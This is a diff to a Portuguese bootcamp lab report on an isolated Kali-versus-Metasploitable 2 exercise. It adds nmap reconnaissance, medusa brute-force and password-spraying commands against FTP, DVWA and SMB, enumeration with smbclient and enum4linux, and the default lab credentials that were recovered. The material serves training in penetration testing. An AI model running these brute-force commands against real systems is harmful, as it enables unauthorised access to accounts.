@@ -6,7 +6,7 @@
 ## 1. Identificação
 
 - **Autor:** Davi — Why`</>` (github.com/DavizeraXxx)
-- **Data dos testes:** [13/12/2026]
+- **Data dos testes:** [dd/mm/aaaa]
 - **Curso:** Bootcamp Cyber Security — DIO
 - **Escopo:** laboratório pessoal, isolado (rede host-only), VMs próprias.
 
@@ -15,42 +15,42 @@
 | Item | Valor |
 |---|---|
 | Hypervisor | VirtualBox [versão] |
-| VM atacante | Kali Linux — IP [192.168.56.10] |
-| VM alvo | Metasploitable 2 — IP [192.168.56.20] |
+| VM atacante | Kali Linux — IP 192.168.56.10 |
+| VM alvo | Metasploitable 2 — IP 192.168.56.101 |
 | Rede | Interna / host-only, sem internet |
 
 ## 3. Reconhecimento (Nmap)
 
 Comando:
 ```
-nmap -p 21,80,139,445 -sV [IP_ALVO]
+nmap -p 21,80,139,445 -sV 192.168.56.101
 ```
 Resultado resumido:
 
 | Porta | Serviço | Versão |
 |---|---|---|
-| 21 | ftp | [vsftpd x.x] |
-| 80 | http | [Apache] |
-| 445 | smb | [Samba] |
+| 21 | ftp | vsftpd 2.3.4 |
+| 80 | http | Apache (DVWA) |
+| 139/445 | smb | Samba 3.0.20 |
 
 ## 4. Execução dos cenários
 
 ### 4.1 FTP
-- Comando: `medusa -h [IP] -U wordlists/usuarios.txt -P wordlists/senhas.txt -M ftp`
-- Credencial encontrada: [usuário / senha]
-- Validação do acesso: [descreva o login FTP bem-sucedido]
-- Evidência: `images/01-ftp-medusa.png`
+- Comando: `medusa -h 192.168.56.101 -U wordlists/usuarios.txt -P wordlists/senhas.txt -M ftp`
+- Credencial encontrada: `msfadmin` / `msfadmin`
+- Validação do acesso: login no FTP com `230 Login successful`
+- Evidências: `images/06-ftp-nmap.png`, `images/07-ftp-medusa.png`, `images/08-ftp-login.png`
 
 ### 4.2 DVWA (web)
-- Comando / parâmetros que funcionaram: [cole aqui]
-- Credencial encontrada: [ ]
+- Comando: `medusa -h 192.168.56.101 -U wordlists/usuarios.txt -P wordlists/senhas.txt -M http` (com os parâmetros de FORM/DIR do DVWA)
+- Credenciais encontradas: `admin/123456`, `root/123456`, `user/password`, entre outras
 - Evidência: `images/02-dvwa-bruteforce.png`
 
-### 4.3 SMB (password spraying)
-- Enumeração de usuários: [ferramenta e resultado]
-- Comando: `medusa -h [IP] -U wordlists/usuarios.txt -p "[senha]" -M smbnt`
-- Resultado: [ ]
-- Evidência: `images/03-smb-spraying.png`
+### 4.3 SMB (enumeração + password spraying)
+- Enumeração: `smbclient -L` (compartilhamentos) e `enum4linux` (usuários)
+- Comando: `medusa -h 192.168.56.101 -U wordlists/usuarios.txt -P wordlists/senhas.txt -M smbnt -t 2`
+- Resultado: `msfadmin` / `msfadmin` — acesso ao `ADMIN$`
+- Evidências: `images/03-smb-enum-shares.png`, `images/04-smb-enum-users.png`, `images/05-smb-spraying.png`
 
 ## 5. Vulnerabilidades e mitigações
 
